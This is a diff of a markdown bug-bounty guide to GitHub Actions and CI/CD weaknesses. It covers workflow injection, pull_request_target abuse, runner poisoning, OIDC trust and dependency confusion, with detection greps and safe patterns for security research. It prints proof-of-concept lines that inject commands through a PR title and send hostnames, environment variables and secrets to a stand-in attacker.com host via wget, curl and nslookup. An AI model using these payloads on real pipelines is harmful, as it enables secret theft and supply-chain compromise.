@@ -45,6 +45,7 @@ bash tools/cicd_scanner.sh owner/repo --output-dir ./findings/target/cicd
 **Output:** `findings/<target>/cicd/scan_results.txt` + `summary.txt`
 
 **What sisakulint finds:**
+
 - Script injection via untrusted context
 - Unpinned actions (tag instead of SHA)
 - `pull_request_target` misuse
@@ -56,9 +57,11 @@ bash tools/cicd_scanner.sh owner/repo --output-dir ./findings/target/cicd
 ## 2. WORKFLOW INJECTION (Critical — Most Common Paid Bug)
 
 ### What It Is
+
 GitHub Actions exposes PR/issue data as context variables. If injected into a `run:` block without sanitization, an attacker controls shell code.
 
 ### Vulnerable Pattern
+
 ```yaml
 # VULNERABLE — attacker controls pr.title
 - name: Print PR title
@@ -67,6 +70,7 @@ GitHub Actions exposes PR/issue data as context variables. If injected into a `r
 ```
 
 ### Safe Pattern
+
 ```yaml
 # SAFE — pass through env var, never interpolate directly
 - name: Print PR title
@@ -76,6 +80,7 @@ GitHub Actions exposes PR/issue data as context variables. If injected into a `r
 ```
 
 ### Injectable Contexts (always check these)
+
 ```
 github.event.pull_request.title
 github.event.pull_request.body
@@ -92,12 +97,14 @@ github.event.inputs.*                      ← workflow_dispatch inputs
 ```
 
 ### PoC Payload
+
 ```
 # PR title / issue title payload:
 "; wget -q -O- attacker.com/$(cat /etc/hostname | base64) #
 ```
 
 ### Detection Grep
+
 ```bash
 # Find injectable patterns in .github/workflows/
 grep -rn '\${{.*github\.event\.\(pull_request\|issue\|comment\|review\|discussion\)' .github/workflows/
@@ -127,11 +134,14 @@ jobs:
 ```
 
 ### Why It's Critical
+
+
 - `pull_request_target` has access to secrets
 - Checkout uses the PR's code
 - Any `run:` step executes attacker-controlled code with access to all org secrets
 
 ### Detection
+
 ```bash
 grep -rn 'pull_request_target' .github/workflows/
 # Then check if the same job does a checkout of the PR head
@@ -143,6 +153,7 @@ grep -A 20 'pull_request_target' .github/workflows/*.yml | grep -E '(head\.sha|h
 ## 4. SECRET EXFILTRATION
 
 ### Secrets That Appear in Logs
+
 ```bash
 # Search for secrets echoed in run: blocks
 grep -rn 'echo.*secrets\.' .github/workflows/
@@ -151,7 +162,9 @@ grep -rn 'env.*secrets\.' .github/workflows/ | grep -v '^#'
 ```
 
 ### GITHUB_TOKEN Abuse
+
 The auto-generated `GITHUB_TOKEN` can be used to:
+
 - Push code to branches
 - Create releases
 - Read all private repo content
@@ -166,6 +179,7 @@ permissions:
 ```
 
 ### PoC — Exfil via DNS
+
 ```bash
 # In an injected run: block
 curl "https://attacker.com/?d=$(printenv | base64 -w0)"
@@ -178,6 +192,7 @@ nslookup "$(printenv SECRET | md5sum | cut -c1-20).attacker.com"
 ## 5. SELF-HOSTED RUNNER POISONING
 
 ### Why It Matters
+
 Public repos with self-hosted runners allow ANY fork to queue jobs on internal machines.
 
 ### Detection
@@ -190,12 +205,15 @@ grep -B5 'self-hosted' .github/workflows/*.yml | grep -E '(pull_request|push)'
 ```
 
 ### Exploit Path
+
+
 1. Fork public repo that uses self-hosted runners
 2. Open PR with malicious workflow step
 3. Job runs on internal self-hosted runner
 4. Access internal network, read instance metadata, exfil secrets
 
 ### PoC Workflow Addition
+
 ```yaml
 # Attacker adds to fork:
 jobs:
@@ -222,6 +240,7 @@ grep -rn 'id-token.*write\|configure-aws-credentials\|google-github-actions\|azu
 ```
 
 ### Exploit: Overly Broad AWS Trust Policy
+
 ```json
 {
   "Condition": {
@@ -235,6 +254,7 @@ grep -rn 'id-token.*write\|configure-aws-credentials\|google-github-actions\|azu
 → Any branch in the org can assume this role.
 
 ### What to Check
+
 ```
 1. What role does the workflow assume? (aws:role: ARN in workflow or secrets)
 2. Is the trust policy scoped to a specific branch? (ref:refs/heads/main)
@@ -247,6 +267,7 @@ grep -rn 'id-token.*write\|configure-aws-credentials\|google-github-actions\|azu
 ## 7. DEPENDENCY CONFUSION / SUPPLY CHAIN
 
 ### Unpinned Actions
+
 ```yaml
 # VULNERABLE — could be hijacked if maintainer's account is compromised
 uses: actions/checkout@v3
@@ -256,6 +277,8 @@ uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683
 ```
 
 ### Dependency Confusion Attack
+
+
 1. Find `package.json` or `requirements.txt` that references internal packages
 2. Check if the internal package name is published on npm/PyPI
 3. Publish a malicious package with a higher version number
@@ -274,7 +297,7 @@ grep -rn 'index-url\|extra-index-url' requirements.txt pip.conf setup.py
 ## 8. BUG CLASS TABLE
 
 | Bug | Trigger | Severity | CVSS Range |
-|-----|---------|----------|-----------|
+| -----|---------|----------|-----------|
 | Workflow injection via PR title | `${{ github.event.pull_request.title }}` in `run:` | Critical | 9.0–10.0 |
 | `pull_request_target` + checkout | Accepts PRs from forks | Critical | 9.0–10.0 |
 | Self-hosted runner on public repo | `runs-on: self-hosted` + public repo | High | 7.5–9.0 |
@@ -291,6 +314,7 @@ grep -rn 'index-url\|extra-index-url' requirements.txt pip.conf setup.py
 ## 9. CHAINING CI/CD BUGS
 
 ### Chain A: IDOR → CI/CD Secret Read
+
 ```
 1. IDOR on /api/repos/{id}/settings → read CI/CD config
 2. Config references internal secret names
@@ -299,6 +323,7 @@ grep -rn 'index-url\|extra-index-url' requirements.txt pip.conf setup.py
 ```
 
 ### Chain B: XSS → GitHub Token Theft
+
 ```
 1. Stored XSS on internal GitHub Enterprise
 2. JS payload reads document.cookie / localStorage for GITHUB_TOKEN
@@ -307,6 +332,7 @@ grep -rn 'index-url\|extra-index-url' requirements.txt pip.conf setup.py
 ```
 
 ### Chain C: Supply Chain → Production Push
+
 ```
 1. Find unpinned action (e.g., uses: corp/internal-action@main)
 2. Fork or compromise corp/internal-action
